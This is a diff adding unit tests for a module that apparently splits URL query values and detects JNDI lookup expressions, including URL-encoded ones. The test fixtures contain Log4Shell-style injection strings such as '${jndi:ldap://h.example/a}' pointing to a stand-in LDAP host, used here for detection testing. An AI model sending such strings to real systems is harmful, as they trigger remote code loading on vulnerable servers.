@@ -232,5 +232,20 @@ class CheckAndCompareTest(unittest.TestCase):
                          {1: 0.2})
 
 
+class SplitJndiPartsTest(unittest.TestCase):
+    def test_only_values_with_an_expression_get_parts(self):
+        url = "https://www.example.com/a/b?x=1&y=2&q=${jndi:ldap://h.example/a}&z=" + "a" * 80
+        got = vp.parts(url, ["split-jndi"])
+        self.assertEqual([p for _, p in got], vp.split_parts(url))
+        self.assertTrue(all(k == vp.KIND["split-jndi"] for k, _ in got))
+        self.assertIn("${jndi:ldap://h.example/a}", [p for _, p in got])
+        self.assertEqual(vp.parts("x=" + "a" * 200, ["split-jndi"]), [])     # no expression
+        self.assertEqual(vp.parts("q=${jndi:ldap://h.example/a}", ["split-jndi"]), [])  # short
+
+    def test_expression_after_decoding(self):
+        value = "x=%24%7Bjndi:ldap://h.example/a%7D&" + "b" * 120
+        self.assertTrue(vp.parts(value, ["split-jndi"]))
+
+
 if __name__ == "__main__":
     unittest.main()
